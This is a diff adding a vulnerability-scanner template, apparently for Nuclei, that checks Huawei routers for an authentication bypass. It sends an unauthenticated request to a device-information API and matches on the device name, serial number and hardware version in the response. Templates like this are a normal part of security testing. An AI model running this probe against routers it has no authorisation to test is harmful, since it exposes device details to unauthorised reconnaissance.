@@ -1,0 +1,33 @@
+id: huawei-router-auth-bypass
+info:
+  name: Huawei Router - Authentication Bypass
+  severity: critical
+  tags:
+  - auth-bypass
+  - router
+  - edb
+  - huawei
+  - vuln
+requests:
+- raw:
+  - 'GET /api/system/deviceinfo HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Accept: application/json, text/javascript, */*; q=0.01
+
+    Referer: {{BaseURL}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: body
+    condition: and
+    words:
+    - DeviceName
+    - SerialNumber
+    - HardwareVersion
